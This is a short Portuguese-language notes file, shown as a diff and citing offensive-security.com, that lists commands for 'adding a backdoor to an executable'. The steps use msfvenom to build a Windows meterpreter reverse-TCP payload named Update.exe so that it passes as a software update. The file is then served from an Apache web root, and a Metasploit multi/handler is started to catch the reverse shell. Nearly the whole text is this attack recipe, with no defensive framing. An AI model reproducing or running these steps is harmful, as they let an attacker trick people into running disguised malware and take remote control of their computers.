@@ -1,0 +1,18 @@
+// doc: offensive-security.com
+
+# Adicionando backdoor em um executável:
+  -> pegar ip
+  -> msfvenom -p windows/meterpreter/reverse_tcp -a x86 platform windows -f exe LHOST=(ip alvo) LPORT=4444 -o Update.exe
+  -> service apache2 start
+  -> cp Update.exe /var/www/html
+  -> cd /var/www/html \ ls
+
+  
+  -> msfconsole
+  -> use multi/handler //shell reverso
+  -> set payload windows/meterpreter/reverse_tcp
+  -> info
+  ->set LHOST (ip que vai escutar)
+  ->set LPORT 4444
+  ->run
+  
